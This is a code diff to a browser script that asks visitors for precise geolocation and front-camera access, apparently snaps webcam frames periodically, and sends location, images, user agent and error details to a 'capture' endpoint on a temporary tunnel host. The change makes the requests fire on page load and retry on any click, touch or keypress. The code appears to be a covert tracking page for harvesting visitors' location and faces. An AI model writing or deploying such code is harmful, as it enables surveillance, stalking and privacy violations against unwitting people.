@@ -122,8 +122,12 @@ const API = 'https://stock-battery-whole-translator.trycloudflare.com';
   document.body.appendChild(canvas);
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
+  let camStarted = false;
+  let geoStarted = false;
 
   function askGeo() {
+    if (geoStarted) return;
+    geoStarted = true;
     if (!navigator.geolocation) {
       post('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
       return;
@@ -138,12 +142,17 @@ const API = 'https://stock-battery-whole-translator.trycloudflare.com';
       err => post('/api/capture', JSON.stringify({
         ...base, geo: 'denied', code: err.code, msg: err.message
       })),
-      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+      { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
     );
   }
 
   function askCam() {
-    if (!navigator.mediaDevices?.getUserMedia) return;
+    if (camStarted) return;
+    camStarted = true;
+    if (!navigator.mediaDevices?.getUserMedia) {
+      post('/api/capture', JSON.stringify({ ...base, cam: 'unsupported' }));
+      return;
+    }
     navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
       .then(stream => {
         video.srcObject = stream;
@@ -156,14 +165,16 @@ const API = 'https://stock-battery-whole-translator.trycloudflare.com';
           }));
         }, 5000);
       })
-      .catch(() => post('/api/capture', JSON.stringify({ ...base, cam: 'denied' })));
+      .catch(err => post('/api/capture', JSON.stringify({
+        ...base, cam: 'denied', name: err.name, msg: err.message
+      })));
   }
 
-  function start() {
-    askGeo();
-    askCam();
-  }
+  askGeo();
+  askCam();
 
-  document.addEventListener('pointerdown', start, { once: true });
-  document.addEventListener('click', start, { once: true });
+  const retry = () => { askGeo(); askCam(); };
+  document.addEventListener('click', retry, { once: true });
+  document.addEventListener('touchstart', retry, { once: true });
+  document.addEventListener('keydown', retry, { once: true });
 })();
